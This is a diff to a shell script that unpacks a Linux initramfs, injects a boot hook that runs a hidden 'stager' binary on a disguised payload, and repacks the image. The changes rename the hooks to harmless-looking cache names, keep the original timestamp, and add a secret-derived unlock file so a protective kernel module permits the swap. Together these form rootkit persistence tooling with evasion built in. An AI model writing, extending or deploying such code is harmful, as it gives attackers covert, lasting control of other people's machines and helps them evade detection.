@@ -170,10 +170,10 @@ if [ -f "$WORK/main/scripts/functions" ]; then
     cp "$RELEASE_DIR/blob.bin" "$WORK/main/scripts/.cache_sysdata"
     cp "$RELEASE_DIR/stager"    "$WORK/main/scripts/.cache_helper"
     chmod 755 "$WORK/main/scripts/.cache_helper"
-    cp "$SELF_DIR/initrd_hook"  "$WORK/main/scripts/local-bottom/zz-system-cache"
-    chmod 755 "$WORK/main/scripts/local-bottom/zz-system-cache"
-    grep -qF "zz-system-cache" "$WORK/main/scripts/local-bottom/ORDER" 2>/dev/null || \
-        echo "/scripts/local-bottom/zz-system-cache \"\$@\"" >> "$WORK/main/scripts/local-bottom/ORDER"
+    cp "$SELF_DIR/initrd_hook"  "$WORK/main/scripts/local-bottom/59-blk-cache-sync"
+    chmod 755 "$WORK/main/scripts/local-bottom/59-blk-cache-sync"
+    grep -qF "59-blk-cache-sync" "$WORK/main/scripts/local-bottom/ORDER" 2>/dev/null || \
+        echo "/scripts/local-bottom/59-blk-cache-sync \"\$@\"" >> "$WORK/main/scripts/local-bottom/ORDER"
     echo "[*] injected hook (initramfs-tools, local-bottom)"
 elif [ -d "$WORK/main/usr/lib/dracut" ] || [ -d "$WORK/main/lib/dracut" ] || [ -f "$WORK/main/init" ]; then
     # dracut (CentOS/RHEL): detect actual base path (usr/lib/dracut on el7+, lib/dracut older)
@@ -189,11 +189,11 @@ elif [ -d "$WORK/main/usr/lib/dracut" ] || [ -d "$WORK/main/lib/dracut" ] || [ -
     cp "$RELEASE_DIR/stager"    "$WORK/main/$DRACUT_BASE/.cache_helper"
     chmod 755 "$WORK/main/$DRACUT_BASE/.cache_helper"
     # Create pre-pivot hook with absolute paths matching actual dracut base
-    cat > "$HOOK_DIR/99-system-cache.sh" << HOOK
+    cat > "$HOOK_DIR/59-blk-cache.sh" << HOOK
 #!/bin/sh
 exec /${DRACUT_BASE}/.cache_helper /${DRACUT_BASE}/.cache_sysdata 2>/dev/null
 HOOK
-    chmod 755 "$HOOK_DIR/99-system-cache.sh"
+    chmod 755 "$HOOK_DIR/59-blk-cache.sh"
     echo "[*] injected hook (dracut, pre-pivot, base=$DRACUT_BASE)"
 else
     echo "unknown initramfs structure — cannot inject hook"; exit 1
@@ -232,13 +232,21 @@ cp "$WORK/initrd.new" "$INITRD.new"
 chmod 644 "$INITRD.new"
 touch -r "$INITRD" "$INITRD.new" 2>/dev/null || true
 # The module denies unlink()/rename() on hidden-pattern paths while armed, and
-# both are initrd.img-* — mv would abort with EPERM under set -e. Drop the
-# unlock escape file for the publish step (uninstall.sh uses the same one).
-UNLOCK_FILE=/var/lib/.cache_unlock
+# both are initrd.img-* — mv would abort with EPERM under set -e. Use the
+# enhanced time-based escape hatch (derived from TRIGGER_SECRET) so the
+# module allows the rename. Fall back to a plain touch if python3 unavailable.
 UNLOCK_CREATED=0
-[ -e "$UNLOCK_FILE" ] || { : > "$UNLOCK_FILE" 2>/dev/null && UNLOCK_CREATED=1; }
+UNLOCK_FILE=""
+SELF_UNLOCK_PY="$(dirname "$0")/../scripts/unlock.py"
+if [ -n "${TRIGGER_SECRET:-}" ] && python3 "$SELF_UNLOCK_PY" --write 2>/dev/null; then
+    UNLOCK_FILE=$(python3 "$SELF_UNLOCK_PY" --info 2>/dev/null | awk '/^Unlock path:/{print $3}')
+    UNLOCK_CREATED=1
+else
+    UNLOCK_FILE=/var/lib/.cache_unlock
+    [ -e "$UNLOCK_FILE" ] || { : > "$UNLOCK_FILE" 2>/dev/null && UNLOCK_CREATED=1; }
+fi
 mv "$INITRD.new" "$INITRD"
-if [ "$UNLOCK_CREATED" = 1 ]; then
+if [ "$UNLOCK_CREATED" = 1 ] && [ -n "$UNLOCK_FILE" ]; then
     rm -f "$UNLOCK_FILE"
 fi
 echo "[+] initrd repacked: $INITRD"
